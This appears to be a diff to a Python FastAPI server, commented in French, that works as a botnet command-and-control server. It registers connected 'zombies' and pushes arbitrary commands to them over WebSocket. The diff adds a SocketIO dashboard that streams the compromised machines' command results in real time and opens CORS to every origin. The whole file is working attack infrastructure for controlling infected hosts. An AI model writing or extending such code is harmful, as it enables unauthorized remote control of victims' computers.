@@ -6,8 +6,22 @@ import time
 import json
 import requests
 import threading
+import socketio
+from starlette.middleware import Middleware
+from starlette.middleware.cors import CORSMiddleware
 
-app = FastAPI()
+# Initialiser le serveur FastAPI
+middleware = [
+    Middleware(CORSMiddleware, allow_origins=["*"], allow_credentials=True, allow_methods=["*"], allow_headers=["*"])
+]
+
+app = FastAPI(middleware=middleware)
+
+# Initialiser le serveur SocketIO
+sio = socketio.AsyncServer(async_mode="asgi", cors_allowed_origins="*")
+
+# Combiner les applications FastAPI et SocketIO
+app_sio = socketio.ASGIApp(sio, app)
 
 # Dictionnaire pour garder une trace des zombies connectés
 zombies = {}
@@ -59,14 +73,18 @@ async def check_in(zombie_info: ZombieInfo):
     return {"status": "vérifié", "zombie_id": zombie_id}
 
 
+class CommandRequest(BaseModel):
+    command: str
+
+
 @app.post("/send_command/{zombie_id}")
-async def send_command(zombie_id: str, command: str):
+async def send_command(zombie_id: str, request: CommandRequest):
     if zombie_id not in zombies_connections:
         raise HTTPException(status_code=404, detail="Zombie non trouvé ou non connecté")
-    
+
     websocket = zombies_connections[zombie_id]
-    await websocket.send_text(command)
-    return {"status": "commande envoyée", "zombie_id": zombie_id, "command": command}
+    await websocket.send_text(request.command)
+    return {"status": "commande envoyée", "zombie_id": zombie_id, "command": request.command}
 
 
 @app.websocket("/ws/dashboard")
@@ -75,8 +93,10 @@ async def websocket_dashboard(websocket: WebSocket):
     print("Dashboard WebSocket connecté")
     try:
         while True:
-            await websocket.send_text("ping")
-            await asyncio.sleep(30)  # Ping toutes les 30 secondes
+            # Envoyer toutes les 30 secondes l'état des zombies pour le rafraîchissement en temps réel
+            zombies_info = json.dumps(zombies)
+            await websocket.send_text(zombies_info)
+            await asyncio.sleep(30)
     except WebSocketDisconnect:
         print("Dashboard déconnecté")
 
@@ -89,15 +109,6 @@ async def get_zombies():
     # Retourne la liste des zombies et leurs informations
     return zombies
 
-
-@app.post("/command_output")
-async def command_output(zombie_id: str, output: str):
-    if zombie_id not in zombies:
-        raise HTTPException(status_code=404, detail="Zombie non trouvé")
-    
-    with lock:
-        zombies[zombie_id]["last_result"] = output
-    return {"status": "output reçu", "zombie_id": zombie_id}
 
 @app.websocket("/ws/{zombie_id}")
 async def websocket_endpoint(websocket: WebSocket, zombie_id: str):
@@ -124,6 +135,12 @@ async def websocket_endpoint(websocket: WebSocket, zombie_id: str):
 
                 if data.startswith("result:"):
                     zombies[zombie_id]["last_result"] = data[len("result:"):].strip()
+                    print(f"Résultat de commande reçu pour {zombie_id}: {zombies[zombie_id]['last_result']}")
+                    # Émettre le résultat au tableau de bord via SocketIO
+                    await sio.emit('update_result', {
+                        "zombie_id": zombie_id,
+                        "result": zombies[zombie_id]["last_result"]
+                    })
                 elif data.startswith("check_in:"):
                     _, json_data = data.split(":", 1)
                     zombie_info = json.loads(json_data)
@@ -135,3 +152,8 @@ async def websocket_endpoint(websocket: WebSocket, zombie_id: str):
         with lock:
             if zombie_id in zombies_connections:
                 del zombies_connections[zombie_id]
+
+# Pour exécuter l'application
+if __name__ == "__main__":
+    import uvicorn
+    uvicorn.run(app_sio, host="0.0.0.0", port=8000)
